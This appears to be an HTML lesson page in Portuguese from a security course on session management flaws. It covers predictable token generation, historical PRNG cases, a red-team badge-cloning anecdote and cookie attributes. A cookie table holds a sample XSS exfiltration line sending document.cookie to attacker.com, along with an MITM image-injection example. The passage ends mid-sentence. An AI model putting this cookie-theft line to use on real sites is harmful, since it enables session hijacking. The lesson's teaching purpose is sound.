@@ -1,0 +1,927 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<title>Falhas no Gerenciamento de Sessão — Aula 0006</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.css">
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.js"></script>
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/contrib/auto-render.min.js" onload="renderMathInElement(document.body, {delimiters: [{left: '$$', right: '$$', display: true}, {left: '$', right: '$', display: false}]});"></script>
+<style>
+/* Segurança da Informação — shared lesson stylesheet, Tufte-inspired */
+:root {
+  --ink: #1a1a1a;
+  --paper: #fdfbf7;
+  --rule: #d8d2c4;
+  --accent: #8a1f11;
+  --code-bg: #f4f1e8;
+  --muted: #6b6559;
+  --ok: #2f6f4e;
+  --bad: #b8341f;
+  --sans: -apple-system, "Segoe UI", Helvetica, Arial, sans-serif;
+  --serif: "Iowan Old Style", "Palatino Linotype", Palatino, Georgia, serif;
+  --mono: "SF Mono", Menlo, Consolas, monospace;
+}
+* { box-sizing: border-box; }
+body {
+  background: var(--paper);
+  color: var(--ink);
+  font-family: var(--serif);
+  font-size: 19px;
+  line-height: 1.55;
+  padding: 3rem 0 6rem;
+}
+h1, h2, h3 { font-family: var(--sans); font-weight: 700; line-height: 1.2; }
+h1 { font-size: 2.1rem; border-bottom: 3px solid var(--ink); padding-bottom: .4rem; margin-bottom: .3rem; }
+.kicker { font-family: var(--sans); text-transform: uppercase; letter-spacing: .08em; font-size: .78rem; color: var(--muted); margin-bottom: .4rem; }
+h2 { font-size: 1.4rem; margin-top: 2.4rem; border-bottom: 1px solid var(--rule); padding-bottom: .2rem; }
+h3 { font-size: 1.1rem; margin-top: 1.6rem; color: var(--accent); }
+p, li { max-width: 68ch; }
+p, ul, ol, blockquote, pre { margin: 0 0 1.15em; }
+ul, ol { padding-left: 1.4em; }
+ul { list-style: disc; }
+ol { list-style: decimal; }
+li { margin-bottom: .3em; }
+li > ul, li > ol { margin-top: .3em; margin-bottom: 0; }
+a { color: var(--accent); }
+code, pre { font-family: var(--mono); font-size: .88em; }
+code { background: var(--code-bg); padding: .1em .35em; border-radius: 3px; }
+pre { background: var(--code-bg); padding: 1rem; overflow-x: auto; border-left: 3px solid var(--accent); border-radius: 3px; }
+pre code { background: none; padding: 0; }
+blockquote { border-left: 3px solid var(--rule); margin-left: 0; padding-left: 1rem; color: var(--muted); font-style: italic; }
+.sidenote, .marginnote {
+  font-size: .9rem; line-height: 1.5; color: var(--muted); font-family: var(--sans);
+  border-left: 3px solid var(--accent); background: var(--code-bg);
+  padding: .7rem 1rem; border-radius: 4px; margin: 1rem 0;
+}
+table { border-collapse: collapse; width: 100%; margin: 1.2rem 0; font-size: .92rem; }
+th, td { border: 1px solid var(--rule); padding: .5rem .7rem; text-align: left; vertical-align: top; }
+th { background: var(--code-bg); font-family: var(--sans); }
+.callout {
+  border: 1px solid var(--rule); border-left: 4px solid var(--accent);
+  background: var(--code-bg); padding: .9rem 1.1rem; border-radius: 4px; margin: 1.4rem 0;
+}
+.callout.warn { border-left-color: #b8860b; }
+.callout.win { border-left-color: #2f6f4e; }
+.source { font-family: var(--sans); font-size: .8rem; color: var(--muted); }
+.nav {
+  font-family: var(--sans); font-size: .85rem; display: flex; justify-content: space-between;
+  border-top: 1px solid var(--rule); margin-top: 3rem; padding-top: 1rem; color: var(--muted);
+}
+.nav a { text-decoration: none; }
+.ask-teacher {
+  font-family: var(--sans); font-size: .85rem; color: var(--muted);
+  border: 1px dashed var(--rule); padding: .7rem 1rem; border-radius: 4px; margin-top: 2rem;
+}
+.quiz { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.quiz summary { font-family: var(--sans); cursor: pointer; font-weight: 600; }
+.quiz .answer { margin-top: .6rem; padding-top: .6rem; border-top: 1px dashed var(--rule); }
+
+
+/* --- exam-prep components (adotado do workspace de Machine Learning) --- */
+.toc { background: #f6f4ee; border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.4rem; margin: 1.5rem 0; }
+.toc h3 { margin-top: 0; font-size: .8rem; text-transform: uppercase; letter-spacing: .04em; color: var(--muted); font-family: var(--sans); }
+.toc ol { margin: 0; padding-left: 1.2rem; }
+.toc li { margin-bottom: .2rem; }
+.steps { counter-reset: step; list-style: none; padding-left: 0; }
+.steps li { counter-increment: step; margin-bottom: .6rem; padding-left: 2.2rem; position: relative; }
+.steps li::before {
+  content: counter(step);
+  position: absolute; left: 0; top: 0;
+  width: 1.6rem; height: 1.6rem; border-radius: 50%;
+  background: var(--accent); color: #fff;
+  font-size: .8rem; font-weight: 700; font-family: var(--sans);
+  display: flex; align-items: center; justify-content: center;
+}
+.pegadinha { border-left: 3px solid var(--bad); padding-left: .8rem; margin: .8rem 0; font-size: .92rem; }
+.reconhecer { background: #eef6ee; border-left: 3px solid var(--ok); padding: .6rem .9rem; margin: .8rem 0; font-size: .92rem; border-radius: 4px; }
+.circulo { display: inline-block; border: 2px solid var(--accent); border-radius: 50%; padding: .05em .55em; font-weight: 700; line-height: 1.6; }
+.calc-problem { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.calc-problem .prompt { font-family: var(--sans); font-weight: 700; font-size: .88rem; color: var(--muted); margin-bottom: .6rem; }
+.calc-problem .origem { font-size: .85rem; color: var(--muted); font-style: italic; margin-bottom: .6rem; }
+.calc-problem .model-answer { font-size: .95rem; }
+</style>
+</head>
+<body>
+<nav id="teach-sidebar" class="fixed inset-y-0 left-0 z-50 hidden w-72 overflow-y-auto bg-neutral-900 px-3 py-4 lg:block">
+<div class="mb-4 px-2">
+<div class="text-[11px] font-semibold uppercase tracking-wider text-neutral-500">Segurança da Informação</div>
+<a href="../MISSION.md" class="text-[11px] text-neutral-500 hover:text-neutral-300">Mission / Resources &rarr;</a>
+</div>
+<div class="mb-1 px-2 text-[11px] font-semibold uppercase tracking-wider text-amber-500">AV1 — Aplicações Web</div>
+<a href="0001-motivacao-panorama-seguranca-cibernetica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">01. Motivação e panorama</a>
+
+<a href="0002-protocolo-http.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">02. Protocolo HTTP</a>
+
+<a href="0003-criptografia-simetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">03. Criptografia simétrica</a>
+
+<a href="0004-criptografia-assimetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">04. Criptografia assimétrica</a>
+
+<a href="0005-simetrica-vs-assimetrica-hibrido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">05. Simétrica vs. assimétrica</a>
+
+<a href="0006-tls-handshake-certificados.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">06. TLS: handshake e certificados</a>
+
+<a href="0007-hsts-e-hardening-https.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">07. HSTS e hardening HTTPS</a>
+
+<a href="0008-falhas-gerenciamento-sessao.html" data-current='1' class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">08. Falhas de gerenciamento de sessão</a>
+
+<a href="0009-falhas-mecanismo-autenticacao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">09. Falhas de autenticação</a>
+
+<a href="0010-falhas-controle-acesso.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">10. Falhas de controle de acesso</a>
+
+<a href="0011-xss-parte-1-refletido-persistido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">11. XSS — Parte 1</a>
+
+<a href="0012-xss-parte-2-dom-based.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">12. XSS — Parte 2 (DOM)</a>
+
+<a href="0013-csrf-e-cors.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">13. CSRF e CORS</a>
+
+<a href="0014-sql-injection-parte-1-union-error.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">14. SQLi — Parte 1</a>
+
+<a href="0015-sql-injection-parte-2-blind.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">15. SQLi — Parte 2 (Blind)</a>
+
+<a href="0016-injecao-xml-xxe.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">16. Injeção de XML (XXE)</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-neutral-500">AV2 — em breve</div>
+<p class="px-2 text-[12px] text-neutral-600 italic">Corrupção de memória fica para depois.</p>
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-sky-500">Simulados (V/F)</div>
+<a href="../simulados/simulado-2026-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2026.1 (gabarito real)</a>
+
+<a href="../simulados/simulado-2025-2.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.2 (gabarito oficial)</a>
+
+<a href="../simulados/simulado-2025-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.1</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-emerald-500">Referência rápida</div>
+<a href="../reference/http-taxonomia-vulnerabilidades-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">HTTP: taxonomia de vulnerabilidades</a>
+
+<a href="../reference/tls-https-hsts-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">TLS / HTTPS / HSTS</a>
+
+<a href="../reference/sessao-autenticacao-controle-acesso-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">Sessão / Auth / Controle de acesso</a>
+
+<a href="../reference/xss-cheat-sheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XSS</a>
+
+<a href="../reference/csrf-cors-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">CSRF / CORS</a>
+
+<a href="../reference/sql-injection-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">SQL Injection</a>
+
+<a href="../reference/xxe-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XXE</a>
+
+</nav>
+<button id="teach-sidebar-toggle" class="fixed left-3 top-3 z-50 rounded bg-neutral-900 px-3 py-2 text-xs text-white lg:hidden">&#9776; Lições</button>
+<script>
+(function(){
+  var sb = document.getElementById('teach-sidebar');
+  var btn = document.getElementById('teach-sidebar-toggle');
+  btn.addEventListener('click', function(){ sb.classList.toggle('hidden'); });
+  var here = location.pathname.split('/').pop();
+  document.querySelectorAll('#teach-sidebar a.sidebar-link').forEach(function(a){
+    var target = a.getAttribute('href').split('/').pop();
+    if (target === here) { a.classList.add('bg-neutral-700','text-white','font-semibold'); }
+  });
+})();
+</script>
+<div class="lg:pl-72"><div class="mx-auto max-w-[1100px] px-4 sm:px-8 lg:px-12">
+
+
+<div class="kicker">Aula 0006 · AV1 · Session Management</div>
+<h1>Falhas no gerenciamento de sessão: da geração do token ao "logout desta TV"</h1>
+
+<p>Você já resolveu o <code>lab02</code> (login que não usa sessão nenhuma), o <code>lab03</code>
+(sessão que autentica mas nunca regenera o ID) e o <code>lab05</code> (a versão corrigida, com
+<code>session_regenerate_id()</code>). O que falta não é "entender o que é um cookie de sessão" —
+é formalizar <em>por que</em> cada atributo existe, que ataque específico ele fecha, e como
+aplicações grandes (a nota sobre Netflix na sua vault é o exemplo usado aqui) escalam esse
+modelo simples de "um cookie, uma sessão" para dezenas de dispositivos simultâneos sem virar
+uma bagunça de segurança.</p>
+
+<div class="callout">
+<strong>Causa raiz, em uma frase.</strong> HTTP é stateless; o cookie de sessão é a única prova
+de identidade que o navegador anexa <em>automaticamente</em> a cada requisição subsequente.
+A RFC 6265 chama isso de <strong>ambient authority</strong> (§8.2): posse do token — não prova
+de quem é o usuário — é o que a aplicação verifica. Todo o resto desta aula é "o que acontece
+quando esse token vaza, é previsível, ou nunca muda."
+</div>
+
+<div class="toc">
+<h3>Nesta aula</h3>
+<ol>
+<li><a href="#geracao-token">Geração do token: previsibilidade é o pecado original</a></li>
+<li><a href="#atributos-cookie">Os cinco atributos do cookie, e o ataque exato que cada um fecha</a></li>
+<li><a href="#session-fixation">Session Fixation: o ID não muda quando deveria</a></li>
+<li><a href="#secure">Secure: por que "meu app é 100% HTTPS" não basta</a></li>
+<li><a href="#httponly">HttpOnly: acesso client-side, não HTTP vs. HTTPS</a></li>
+<li><a href="#boas-praticas-token">Boas práticas adicionais sobre manipulação de token</a></li>
+<li><a href="#logs">Tokens e credenciais em logs de aplicação</a></li>
+<li><a href="#multiplas-sessoes">Gerenciamento de múltiplas sessões simultâneas</a></li>
+</ol>
+</div>
+
+<h2 id="geracao-token">1. Geração do token: previsibilidade é o pecado original</h2>
+
+<div class="reconhecer">
+<strong>Pra que serve saber isso / como reconhecer no problema.</strong> Todo atributo de cookie
+correto (seção 2) protege um valor — mas não garante nada sobre <em>como</em> esse valor foi
+gerado. No código ou no comportamento observado de uma aplicação, o sinal de alerta é: o token
+muda de forma <strong>previsível</strong> entre requisições/usuários (sequencial, derivado de
+dado público como login+data, baseado em timestamp, ou visivelmente "decorado" mas determinístico).
+Se você consegue prever o próximo valor sabendo o método e alguns exemplos anteriores, o
+atributo de cookie mais bem configurado do mundo não salva a aplicação.
+</div>
+
+<p>Antes de falar de atributos de cookie, os slides oficiais colocam a geração do token como
+a primeira falha, e com razão: um cookie com todos os atributos corretos não serve de nada se
+o valor em si pode ser adivinhado. O professor resume o princípio numa frase: <strong>"se
+alguém capturar o token, você sofre um sequestro de sessão; mas se alguém <em>prever</em> o
+token que você gerou, você também sofre uma sequestração."</strong> A geração precisa ser feita
+de forma que não seja possível prever o valor gerado para outro usuário — mesmo sabendo o
+método e alguns exemplos já gerados.</p>
+
+<h3>1.1 Não é só cookie de sessão: todo "token de uso único" tem o mesmo risco</h3>
+
+<p>O cuidado com geração vale para qualquer identificador único e imprevisível associado a uma
+transação — cookie de sessão é só o caso mais comum, e normalmente o menos problemático na
+prática porque costuma ser delegado a um <code>session_id</code> de biblioteca. Os casos onde
+esse cuidado costuma faltar:</p>
+<ul>
+<li><strong>Link de confirmação de e-mail.</strong> Como a aplicação sabe que você é dono de um
+e-mail? Manda um link com um token; sem esse token, não haveria como associar o clique a um
+usuário específico.</li>
+<li><strong>Link de "esqueci minha senha".</strong> Mesmo mecanismo, risco mais grave: se o token
+de reset é previsível, o cenário de ataque é direto — "vou resetar a senha do Rafael, sei qual
+token foi gerado pra ele, adivinho a URL que ele receberia, e troco a senha dele antes que ele
+mesmo veja o e-mail." Este workspace já documenta o caso concreto disso na Aula 0007 (achado
+V-14 do seu pentest: token de reset sequencial e sem expiração) — vale reler aquela seção com
+esta lente: é exatamente o mesmo bug de geração, só que explorado no fluxo de reset em vez do
+fluxo de sessão.</li>
+<li><strong>Token de CSRF</strong> (antecipando a Aula 0011). Um token de CSRF adivinhável não
+protege nada — precisa da mesma imprevisibilidade que um token de sessão.</li>
+<li><strong>2FA por e-mail ou "login por link".</strong> Se o segundo fator (ou até o único
+fator) de autenticação é um link/código mandado por e-mail em vez de um app TOTP, o valor
+enviado é, de novo, um token com o mesmo requisito de imprevisibilidade.</li>
+<li><strong>JWT sem assinatura verificada.</strong> Um JWT é um payload em base64 mais uma
+assinatura; quem garante que ninguém forjou o conteúdo é a verificação da assinatura no
+servidor. Se o servidor aceita <code>alg=none</code> ou simplesmente não verifica a assinatura
+recebida, qualquer um pode montar um payload dizendo "este usuário está autenticado, é admin" e
+o servidor aceita como válido — uma categoria de "token forjável" tão grave quanto um PRNG
+fraco, só que por ausência de verificação em vez de previsibilidade de geração.</li>
+</ul>
+
+<h3>1.2 Como um adversário decompõe um token "que parece aleatório"</h3>
+
+<p>O exemplo do slide: <code>6c6f67696e3d6866613b646174613d31322f30352f323032333b696e6465783d32</code>
+parece aleatório à primeira vista, mas é só <code>login=hfa;data=12/05/2023;index=2</code> em
+hex ASCII — trivial de decodificar assim que se reconhece o padrão. Em aula, o professor usa um
+exemplo equivalente em base64 (<code>base64("login=HFA&data=...")</code>) para demonstrar o
+raciocínio de um adversário, passo a passo:</p>
+<ol>
+<li>Ele coleta vários tokens de usuários diferentes e olha se há um padrão visual comum.</li>
+<li>Decodifica um deles (base64 não é criptografia, é só codificação) e reconhece a estrutura:
+<code>login=</code> seguido do valor do login, depois <code>data=</code> seguido de uma data.</li>
+<li>Comparando tokens de contas distintas, nota que os fragmentos <code>login=</code> e
+<code>data=</code> se repetem <strong>literalmente</strong> em todos — só o conteúdo entre esses
+marcadores muda.</li>
+<li>Se ele já sabe o login da vítima (é público, ou é o próprio e-mail), a parte
+<code>login=</code> deixa de ser incógnita. Resta descobrir a data — e datas não são
+aleatórias: podem ser inferidas (data de cadastro, data do dia, quantidade de logins/dispositivos).</li>
+</ol>
+<p>O ponto do professor: "o espaço de busca que você tinha pra descobrir um token desse tamanho
+se reduziu drasticamente." Um valor que parecia ter toda a entropia de uma string aleatória de
+dezenas de caracteres vira, na prática, uma busca por um punhado de datas plausíveis — trivial
+de automatizar com um script que gera candidatos e testa cada um contra a aplicação até um
+retornar "autenticado".</p>
+
+<div class="pegadinha">
+<strong>Pegadinha — "E se eu usar hash em vez de concatenar em claro?"</strong> É a pergunta que a
+turma faz, e a resposta é direta: não resolve sozinho. Um hash de <code>"login=" + login</code> sem
+nenhum segredo/sal imprevisível ainda é <strong>determinístico</strong> — exemplo dado em aula:
+<code>token = SHA256("login=" + login)</code> para <code>login=admin</code>. Quem sabe que o
+token é gerado assim pode gerar localmente o hash candidato para qualquer login conhecido
+("Pedro" completo, com índice 1, 2, 3...) e testar contra a aplicação até um bater. O espaço de
+busca não é o espaço do hash (2<sup>256</sup>), é o espaço de <em>valores de entrada plausíveis</em>
+(nomes de usuário conhecidos), que é minúsculo. "Onde está a segurança nesse caso? É as pessoas
+não saberem que o token é gerado assim" — ou seja, segurança por obscuridade, que deve ser
+evitada como único mecanismo de defesa.
+</div>
+
+<h3>1.3 "Ofuscado" não é "seguro": o incremento de 7 alternando sinal</h3>
+
+<p>Um exemplo real (e um tanto cômico) contado em aula: um desenvolvedor gerava um token a
+partir de dados do usuário e, "pra variar", inseria alguns bytes extras no meio calculados com
+um incremento de <strong>7</strong> em vez de 1 — mas alternando o sinal a cada geração: primeiro
+token +7, segundo -14, terceiro +21, quarto -28. A lógica dele era que ninguém notaria um
+padrão baseado em 7 com sinal alternado tão facilmente quanto notaria um incremento simples de
+1, 2, 3. Mas continua sendo, estruturalmente, <strong>um número sequencial</strong> — só com um
+passo maior e mais "decorado". A fé do desenvolvedor de que "ninguém vai descobrir" foi maior
+do que o esforço de simplesmente usar uma biblioteca de CSPRNG pronta. A lição: às vezes o
+programador "quer brilhar" reinventando geração de token em vez de usar o primitivo certo — e é
+exatamente aí que ele se lasca.</p>
+
+<h3>1.4 Padrões clássicos de geração fraca (resumo)</h3>
+<ul>
+<li><strong>Token derivado de dados do usuário</strong> concatenados/codificados sem segredo
+(seção 1.2).</li>
+<li><strong>Sequenciais</strong> — índice 1, 2, 3... ou o exemplo "ofuscado" da seção 1.3.</li>
+<li><strong>Baseados em timestamp</strong> (<code>token = hash(login + get_time())</code>).
+Parece inofensivo, mas para forjar a sessão de alguém basta saber o login e a hora aproximada
+da autenticação — se a granularidade for em segundos, a força bruta da janela de tempo é
+trivialmente rápida.</li>
+<li><strong>PRNG fraco.</strong> "Aleatório" e "criptograficamente seguro" não são sinônimos —
+a mitigação correta é sempre um CSPRNG (<code>/dev/urandom</code>, <code>secrets.token_bytes</code>
+em Python, <code>crypto.randomBytes</code> em Node) com pelo menos 128 bits de entropia, nunca
+<code>rand()</code> ou <code>Math.random()</code>.</li>
+</ul>
+
+<h3>1.5 Dois estudos de caso históricos completos</h3>
+
+<p><strong>PHP <code>session_start()</code> — do "isso é só teórico" ao PoC de Samy Kamkar.</strong>
+Em 2001, pesquisadores acadêmicos apontaram que o gerador de números pseudoaleatórios usado
+pelo PHP para compor o <code>PHPSESSID</code> não era criptograficamente seguro — a comunidade
+PHP respondeu, essencialmente, "isso não é explorável na prática, é coisa de acadêmico
+inventando problema", e ninguém corrigiu. Em 2010, quase dez anos depois, <strong>Samy
+Kamkar</strong> publicou uma prova de conceito prática mostrando que era, sim, possível prever
+sessões PHP geradas sob certas condições e, por consequência, sequestrar sessões de qualquer
+usuário sem nunca ter capturado um cookie. <span class="sidenote">Guarde esse nome: Samy Kamkar
+é o mesmo autor do worm "Samy" que se autopropagou pelo MySpace via XSS armazenado em 2005 — ele
+reaparece nas Aulas 0009/0010 como o exemplo canônico de self-propagating XSS. Duas décadas de
+carreira, dois dos exemplos mais citados da disciplina.</span></p>
+
+<p><strong>MIFARE Classic e a cifra Crypto1.</strong> Os cartões de acesso RFID MIFARE Classic
+(NXP) usam uma cifra proprietária chamada Crypto1, cujo gerador pseudoaleatório interno também
+é previsível — quebrada por engenharia reversa acadêmica por volta de 2009, o que permite clonar
+o cartão com equipamento relativamente barato. "Professor, mas eu uso isso?" — sim, porque no
+modelo de ameaça de muita organização é um risco aceitável: um cartão MIFARE Classic é
+significativamente mais barato de produzir (e substituir em escala) do que um cartão com cifra
+robusta, e montar uma operação de clonagem confiável também tem custo — o risco residual é
+aceito conscientemente, não por ignorância.</p>
+
+<div class="callout">
+<strong>Anedota do professor — engajamento de red team físico, 2018.</strong>
+Um dos últimos projetos de campo do professor: ele e um colega (apelidado "Toronto" — nome
+verdadeiro, não codinome) foram contratados para testar a segurança física de um escritório em
+São Paulo (matriz inglesa). Objetivo: entrar no prédio, plantar um dispositivo na rede interna,
+extrair dados e mandar para fora, sem ser detectado. Passaram 2–3 dias observando o modus
+operandi dos funcionários e descobriram que os crachás de acesso usavam uma cifra fraca e
+clonável (parecida com MIFARE, não exatamente a mesma) — compraram cerca de dez clonadores no
+Mercado Livre até acharem um que funcionasse bem.
+<br><br>
+A campanha teve duas fases. Primeiro, engenharia social de proximidade: seguiram funcionários
+que saíram para almoçar numa rua movimentada, aproximando o clonador do crachá sem que a vítima
+percebesse — "Toronto" conseguiu clonar um crachá, mas levou uma bronca por parar no meio da rua
+durante a operação. Segundo, <strong>pretexting</strong>: passaram uma semana se passando por
+uma empresa de TI interessada em alugar uma sala no mesmo prédio — foram com uma colega
+"vendedora" que negociava a visita à sala enquanto "Toronto", usando o crachá clonado, entrava
+como se fizesse parte da equipe do cliente, chegava a uma mesa vazia, plantava o dispositivo na
+rede interna numa sexta à tarde, e saía. A equipe do cliente não ficou nada satisfeita quando a
+dupla voltou dias depois para recuperar o equipamento plantado.
+<br><br>
+Detalhe de risco profissional citado à parte: nesse tipo de engajamento sempre se anda com uma
+"carta de soltura" (autorização formal do cliente, para o caso de abordagem pela polícia ou pela
+segurança do prédio) — na revisão pós-projeto perceberam que a carta estava com o ano errado, o
+que poderia ter complicado seriamente a situação se alguém tivesse conferido a data.
+<br><br>
+A moral que o professor tira disso para a disciplina: criptografia fraca em hardware físico
+(RFID de controle de acesso) não é uma preocupação acadêmica abstrata — ela vira, na prática, a
+porta de entrada literal para um engajamento ofensivo completo contra a rede interna de uma
+empresa.
+</div>
+
+<p><strong>JetBrains.</strong> Outro caso citado em aula: uma geração de token de sessão
+previsível encontrada em produtos JetBrains — mesma categoria de falha (padrão de geração fraco
+o suficiente para permitir prever valores futuros), reforçando que esse não é um erro raro nem
+exclusivo de aplicações amadoras.</p>
+
+<span class="sidenote">O mesmo raciocínio de entropia vai reaparecer na Aula 0007 para tokens de
+reset de senha (V-14) — é o mesmo bug de fundo (gerador previsível), só que explorado em outro
+fluxo. Vale conectar mentalmente os dois casos.</span>
+
+<h2 id="atributos-cookie">2. Os cinco atributos do cookie, e o ataque exato que cada um fecha</h2>
+
+<div class="reconhecer">
+<strong>Pra que serve saber isso / como reconhecer no problema.</strong> Em código ou em Burp/DevTools,
+olhe o <code>Set-Cookie</code> de qualquer resposta de login: cada atributo ausente é um ataque
+específico habilitado, não uma falha genérica de "configuração ruim". A tabela abaixo é literalmente
+um mapa 1:1 — memorize por ataque, não por atributo, porque é assim que a pergunta aparece na prova
+("qual ataque este cookie permite?" é mais comum que "quais atributos faltam?").
+</div>
+
+<table>
+<tr><th>Atributo</th><th>Mecanismo (RFC 6265)</th><th>Ataque se ausente/mal configurado</th></tr>
+<tr><td><code>Domain</code></td><td>Escopo de host. Sem o atributo, o cookie é <em>host-only</em>
+(só volta para o host exato, RFC 6265 §5.3, host-only-flag). Com <code>Domain=exemplo.com</code>,
+o cookie domain-matcheia qualquer subdomínio.</td>
+<td>Um subdomínio menos confiável (<code>blog.theffz.net</code>, muitas vezes rodando CMS de
+terceiros) pode <strong>setar</strong> um cookie com <code>Domain=.theffz.net</code> que substitui
+o cookie de sessão do domínio principal — é o cenário exato dos slides: a vítima nunca visitou
+o domínio malicioso diretamente, só precisou acessar um link controlado pelo atacante para ter
+seu cookie "fixado" com um valor conhecido (isso é <strong>session fixation via subdomínio</strong>,
+ver seção 3).</td></tr>
+<tr><td><code>Path</code></td><td>Escopo de caminho. RFC 6265 §4.1.2.4 já avisa: "não pode ser
+usado para isolamento de segurança".</td>
+<td>Não é uma fronteira de confiança — qualquer aplicação no mesmo host pode setar um cookie
+com <code>Path=/</code> e sobrescrever/ler o de outro path. Serve para organização, não para
+isolar apps multi-tenant no mesmo domínio.</td></tr>
+<tr><td><code>SameSite</code></td><td><code>Strict</code> bloqueia cookie em toda requisição
+cross-site; <code>Lax</code> (default nos browsers modernos) permite em navegação top-level
+via GET; <code>None</code> remove a restrição — e exige <code>Secure</code>.</td>
+<td>Vetor primário de CSRF (ver Aula 0011), não de session hijacking direto — mas um
+<code>SameSite=None</code> sem <code>Secure</code> é rejeitado pelo browser desde 2020 (Chrome
+80+), o que description já é uma defesa em profundidade "de graça".</td></tr>
+<tr><td><code>Secure</code></td><td>Cookie só trafega em canal "seguro" (tipicamente TLS).</td>
+<td>Sem ele, o mesmo cookie usado em <code>https://</code> também é enviado se o atacante
+conseguir forçar <em>uma única</em> requisição HTTP ao mesmo host — o cenário clássico dos
+slides: MITM na rede local injeta uma tag <code>&lt;img src="http://theffz.net/i.jpg"&gt;</code>
+numa página não relacionada; o browser da vítima manda o cookie de sessão em texto claro no
+GET HTTP, mesmo que 100% do resto do tráfego seja HTTPS. <strong>É exatamente o problema que
+HSTS resolve</strong> (aula anterior) — Secure protege o cookie, HSTS protege a conexão inteira
+contra ser rebaixada para HTTP em primeiro lugar.</td></tr>
+<tr><td><code>HttpOnly</code></td><td>Cookie inacessível via <code>document.cookie</code> ou
+qualquer API "não-HTTP".</td>
+<td>Sem ele, um único XSS refletido ou persistido (aulas 0009–0010) vira sequestro de sessão
+completo via <code>fetch('//attacker.com?c='+document.cookie)</code>.</td></tr>
+</table>
+
+<div class="callout warn">
+<strong>RFC 6265 §8.6 — Secure não é integridade, só confidencialidade.</strong> Isso é
+contraintuitivo e vale memorizar: um atacante ativo em rede (MITM sem TLS terminado) não
+consegue <em>ler</em> um cookie <code>Secure</code>, mas pode <strong>sobrescrevê-lo</strong>
+via uma resposta HTTP não autenticada no mesmo host, se a vítima fizer uma requisição HTTP
+para esse host em algum momento. Esse é o mecanismo formal por trás do "cookie tossing" e de
+parte dos ataques de session fixation forçada via downgrade — outro motivo pelo qual HSTS
+(que impede a requisição HTTP de sequer sair do browser) fecha uma lacuna que o atributo
+Secure sozinho não fecha.
+</div>
+
+<div class="callout win">
+<strong>Indo além da RFC 6265: prefixos <code>__Host-</code> e <code>__Secure-</code>.</strong>
+Nenhum atributo de cookie da RFC 6265 impede que um subdomínio "empurre" um cookie que
+sobrescreve o do domínio pai (o ataque de <code>Domain</code> acima). A correção que os
+browsers modernos adotaram não é um atributo — é uma <strong>convenção de nome</strong> imposta
+no parser do <code>Set-Cookie</code>: um cookie chamado <code>__Host-session</code> só é aceito
